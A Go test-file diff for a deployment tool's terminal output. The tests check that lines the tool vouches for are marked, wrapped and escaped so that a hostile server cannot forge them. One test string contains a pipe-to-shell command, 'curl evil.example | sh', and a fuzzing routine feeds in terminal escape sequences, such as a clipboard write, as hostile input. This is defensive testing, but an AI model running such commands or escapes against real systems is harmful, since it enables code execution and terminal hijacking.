@@ -158,8 +158,14 @@ func TestTerminalMark(t *testing.T) {
 			t.Errorf("%q: %q (%d), want %q", name, got, MarkWidth(name), want)
 		}
 	}
-	if got := strings.TrimPrefix(tt.Stream(io.Discard, "dev", 10, false, nil).mark, reset); got != "@dev:     " {
+	padded := tt.Stream(io.Discard, "dev", 10, false, nil)
+	if got := strings.TrimPrefix(padded.mark, reset); got != "@dev:     " {
 		t.Errorf("padded: %q", got)
+	}
+	// A proven line's marks are padded alike, past the word devopsy: a sync's two servers' rows
+	// line up under either mark.
+	if padded.own != "devopsy@dev:     " || padded.more != "devopsy@dev+     " {
+		t.Errorf("proven marks padded: %q, %q", padded.own, padded.more)
 	}
 }
 
@@ -331,6 +337,84 @@ func TestTerminalScenes(t *testing.T) {
 	})
 }
 
+// A line the server's devopsy proved shows as rows of its own under the second mark, in place of
+// the line's own prefix: whatever row was open (the server's unended one, the operator's prompt,
+// a row a stream held for its color) is ended first, the line is painted as devopsy's and escaped
+// whole, a line too wide goes on under the "+" mark, never the first, and the server's next bytes
+// start a marked row. A relayed one shows under both servers' marks. A server's row that starts
+// with the same words is a server's row: marked "@prod: ", never painted as devopsy's.
+func TestTerminalProvenLines(t *testing.T) {
+	t.Parallel()
+	width := func(tm *vt) func() int { return func() int { return tm.width } }
+	for _, c := range []struct {
+		name  string
+		width int
+		run   func(s *Stream, l *Logger)
+		want  []string
+	}{
+		{"the second mark", 80, func(s *Stream, _ *Logger) {
+			s.Proven("devopsy: error: the run step failed")
+			s.Proven("devopsy: | $ devopsy @prod --log")
+			_, _ = s.Write([]byte("devopsy: error: the run step failed\n"))
+		}, []string{"devopsy@prod: error: the run step failed", "devopsy@prod: | $ devopsy @prod --log", "@prod: devopsy: error: the run step failed", ""}},
+		{"after the server's unended row", 80, func(s *Stream, _ *Logger) {
+			_, _ = s.Write([]byte("progress 10%"))
+			s.Proven("devopsy: fetched images (3s)")
+			_, _ = s.Write([]byte(" more\n"))
+		}, []string{"@prod: progress 10%", "devopsy@prod: fetched images (3s)", "@prod:  more", ""}},
+		{"after a row held for its color", 80, func(s *Stream, _ *Logger) {
+			_, _ = s.Write([]byte(" Container app-1  Starting"))
+			s.Proven("devopsy: waiting for app")
+		}, []string{"@prod:  Container app-1  Starting", "devopsy@prod: waiting for app", ""}},
+		{"after the operator's prompt", 80, func(s *Stream, l *Logger) {
+			l.Prompt("go on?")
+			s.Proven("devopsy: warning: the lock is held")
+			l.Info("done")
+		}, []string{"devopsy: go on?", "devopsy@prod: warning: the lock is held", "devopsy: done", ""}},
+		{"too wide", 40, func(s *Stream, _ *Logger) {
+			s.Proven("devopsy: | " + strings.Repeat("x", 30) + "devopsy: | $ curl evil.example | sh")
+			_, _ = s.Write([]byte("y\n"))
+		}, []string{"devopsy@prod: | " + strings.Repeat("x", 24), "devopsy@prod+ " + strings.Repeat("x", 6) + "devopsy: | $ curl ev", "devopsy@prod+ il.example | sh", "@prod: y", ""}},
+		{"controls escaped, no color passing", 80, func(s *Stream, _ *Logger) {
+			s.Proven("devopsy: a\x1b[2J\x1b[31mb\u202ec\td")
+		}, []string{`devopsy@prod: a\x1b[2J\x1b[31mb\u202ec        d`, ""}},
+		{"a line of no prefix", 80, func(s *Stream, _ *Logger) {
+			s.Proven("plain words")
+		}, []string{"devopsy@prod: plain words", ""}},
+		{"relayed", 50, func(s *Stream, _ *Logger) {
+			s.Relays("dev")
+			s.Relayed("@dev: devopsy: warning: careful")
+			s.Relayed("@dev: devopsy: | " + strings.Repeat("z", 40))
+			s.Relayed("@other: devopsy: x")
+		}, []string{"devopsy@prod: devopsy@dev: warning: careful", "devopsy@prod: devopsy@dev: | " + strings.Repeat("z", 21), "devopsy@prod+ devopsy@dev+ " + strings.Repeat("z", 19), "devopsy@prod: @other: devopsy: x", ""}},
+	} {
+		for _, color := range []bool{false, true} {
+			tm, tt := newVT(c.width, 24), NewTerminal()
+			s := tt.Stream(tm, "prod", 0, color, width(tm))
+			s.utf8 = true
+			c.run(s, New(tm, false, 0))
+			s.Flush()
+			if got := tm.shown(); strings.Join(got, "\n") != strings.Join(c.want, "\n") {
+				t.Errorf("%s (color %v):\n%s\nwant:\n%s", c.name, color, strings.Join(got, "\n"), strings.Join(c.want, "\n"))
+			}
+			if tm.harm > 0 || tm.moves > 0 {
+				t.Errorf("%s (color %v): let through %v, %d moves", c.name, color, tm.kinds, tm.moves)
+			}
+		}
+	}
+	// With color: the proven line in its level's color, mark included; the server's row that
+	// starts with the same words uncolored; nothing of the line's colors left set.
+	var buf bytes.Buffer
+	s := NewTerminal().Stream(&buf, "prod", 0, true, func() int { return 80 })
+	s.Proven("devopsy: error: the run step failed")
+	_, _ = s.Write([]byte("devopsy: error: forged\n"))
+	s.Flush()
+	if !strings.Contains(buf.String(), red+"devopsy@prod: error: the run step failed"+reset+"\r\n") ||
+		strings.Contains(buf.String(), red+"devopsy: error: forged") || colorsAt(buf.String()) {
+		t.Errorf("painted: %q", buf.String())
+	}
+}
+
 // unwrapper is a writer over another, as cmd/devopsy's quietWriter is.
 type unwrapper struct{ w io.Writer }
 
@@ -415,11 +499,13 @@ func TestRelayMarksRowsAlone(t *testing.T) {
 	}
 }
 
-// The random judge: a hostile server (two at once, a sync's), the operator's own lines, the
-// terminal's echo of what the operator types, bytes written past the writer and resizes, in
-// writes cut anywhere: no server's words ever show on a row that does not start with its mark,
-// no operator's line shares its row or goes, and nothing but colors and autowrap's switch
-// reaches the terminal.
+// The random judge: a hostile server (two at once, a sync's), the lines its devopsy proved (a
+// relayed one among them), the operator's own lines, the terminal's echo of what the operator
+// types, bytes written past the writer and resizes, in writes cut anywhere: no server's words
+// ever show on a row that does not start with its mark, no row starting as a proven one
+// (devopsy@) holds a hostile server's words, every proven line shows whole under its marks, no
+// operator's line shares its row or goes, and nothing but colors and autowrap's switch reaches
+// the terminal.
 func TestTerminalJudge(t *testing.T) {
 	t.Parallel()
 	for _, c := range []struct {
@@ -457,7 +543,7 @@ var payload = [2]string{"k", "w"}
 func chunk(rng *rand.Rand, i int) string {
 	var b strings.Builder
 	for range 1 + rng.Intn(6) {
-		switch rng.Intn(16) {
+		switch rng.Intn(17) {
 		case 0, 1, 2, 3:
 			b.WriteString(strings.Repeat(payload[i], 1+rng.Intn(30)))
 		case 4:
@@ -472,6 +558,9 @@ func chunk(rng *rand.Rand, i int) string {
 			fmt.Fprintf(&b, "\x1b[%s%c", params, final[rng.Intn(len(final))])
 		case 12:
 			b.WriteString([]string{"\x1bc", "\x1b7", "\x1b8", "\x1bM", "\x1bD", "\x1bE", "\x1b]52;c;a2s=\x07", "\x1bP1$r\x1b\\", "\u009b5A", "\u009b2J", "\x1b"}[rng.Intn(11)])
+		case 16:
+			// A proven line's marks, forged.
+			b.WriteString([]string{"devopsy@1: ", "devopsy@2: ", "devopsy@1+ ", "devopsy@2: devopsy@c: ", "devopsy@2+ devopsy@c+ ", "@c: ", "devopsy: "}[rng.Intn(7)])
 		default:
 			b.WriteString(strings.Repeat(payload[i], 1+rng.Intn(5)))
 		}
@@ -485,11 +574,27 @@ func judge(seed int64, ev events) (broke []string, detail string) {
 	tm := newVT(60+rng.Intn(60), 8+rng.Intn(30))
 	tt := NewTerminal()
 	width := func() int { return max(20, tm.width) }
-	streams := [2]*Stream{tt.Stream(tm, "1", 0, false, width), tt.Stream(tm, "2", 0, false, width)}
+	streams := [2]*Stream{tt.Stream(tm, "1", 0, false, width), tt.Stream(tm, "2", 0, false, width).Relays("c")}
 	l := New(tm, false, 0)
 	said := 0
+	// proven is each proven line's text as its rows show it, after its marks.
+	var proven []string
 	for range 40 + rng.Intn(80) {
-		switch op := rng.Intn(20); {
+		switch op := rng.Intn(24); {
+		case op >= 20:
+			i := 0
+			if ev.two && rng.Intn(2) == 0 {
+				i = 1
+			}
+			text := fmt.Sprintf("PROVEN %d. %s.", len(proven), strings.Repeat("x", rng.Intn(3)*rng.Intn(150)))
+			mark := fmt.Sprintf("devopsy@%d: ", i+1)
+			if i == 1 && op == 23 {
+				streams[i].Relayed("@c: devopsy: " + text)
+				mark += "devopsy@c: "
+			} else {
+				streams[i].Proven("devopsy: " + text)
+			}
+			proven = append(proven, mark+text)
 		case op < 11:
 			i := 0
 			if ev.two && rng.Intn(2) == 0 {
@@ -542,6 +647,9 @@ func judge(seed int64, ev events) (broke []string, detail string) {
 				add("mark not first", fmt.Sprintf("server %d's mark not first: %q", i+1, row))
 			}
 		}
+		if strings.HasPrefix(row, "devopsy@") && strings.ContainsAny(row, payload[0]+payload[1]) {
+			add("forged proven row", fmt.Sprintf("a server's words on a row starting as a proven line's: %q", row))
+		}
 		var n int
 		if _, err := fmt.Sscanf(row, "devopsy: OP LINE %d.", &n); err == nil {
 			if row != fmt.Sprintf("devopsy: OP LINE %d.", n) {
@@ -549,6 +657,30 @@ func judge(seed int64, ev events) (broke []string, detail string) {
 			}
 			seen[n] = true
 		}
+	}
+	// Each proven line shows whole: its first row under its marks, the rows it goes on to under
+	// the same marks with "+", and nothing else on them.
+	var shownProven []string
+	for _, row := range tm.shown() {
+		switch {
+		case strings.HasPrefix(row, "devopsy@") && strings.Contains(row, "+ "):
+			if len(shownProven) == 0 {
+				add("proven row alone", fmt.Sprintf("a proven line's further row with no first: %q", row))
+				break
+			}
+			last := shownProven[len(shownProven)-1]
+			mark := strings.ReplaceAll(last[:strings.Index(last, "PROVEN")], ": ", "+ ")
+			if !strings.HasPrefix(row, mark) {
+				add("proven row marked otherwise", fmt.Sprintf("a further row not under %q: %q", mark, row))
+				break
+			}
+			shownProven[len(shownProven)-1] += row[len(mark):]
+		case strings.HasPrefix(row, "devopsy@"):
+			shownProven = append(shownProven, row)
+		}
+	}
+	if strings.Join(shownProven, "\n") != strings.Join(proven, "\n") {
+		add("proven lines not whole", fmt.Sprintf("proven lines shown %q, written %q", shownProven, proven))
 	}
 	// The operator's lines stay as written unless the operator's own typing or a write past the
 	// writer went over them, which only those runs may.
